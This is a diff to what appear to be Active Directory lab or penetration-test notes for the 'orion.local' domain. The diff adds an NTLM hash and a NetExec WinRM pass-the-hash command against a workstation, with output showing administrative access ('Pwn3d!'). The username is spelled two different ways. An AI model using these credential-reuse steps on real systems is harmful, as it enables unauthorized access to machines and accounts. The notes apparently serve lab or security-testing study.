@@ -317,14 +317,27 @@ Certipy v5.1.0 - by Oliver Lyak (ly4k)
 
 ```
 
+
 ## Initial Access 
 
 ```
 DOMAIN=orion.local
-IP=10.0.0.5
-USER=d.miller
-PASS=Summer2026!
+IP=10.0.0.6
+USER=m.write
+HASH='1b4f4e8d871ad063ffded46cc620bbf6'
 ```
+#### mind the target machine is the work station one and test with this tool
+
+
+```nxc winrm 10.0.0.6 -u 'm.white' -H '1b4f4e8d871ad063ffded46cc620bbf6'
+
+WINRM       10.0.0.6        5985   WS-IT            [*] Windows 11 / Server 2025 Build 26100 (name:WS-IT) (domain:orion.local) 
+WINRM       10.0.0.6        5985   WS-IT            [+] orion.local\m.white:1b4f4e8d871ad063ffded46cc620bbf6 (Pwn3d!)
+WINRM       10.0.0.6        5985   WS-IT            [-] Provided Neo4J credentials (neo4j:bloodhoundcommunityedition) are not valid.
+WINRM       10.0.0.6        5985   WS-IT            [-] Neo4J does not seem to be available on bolt://127.0.0.1:7687.
+
+```
+
 
 ## Post Exploitation 
 ## Privilege Escalation 
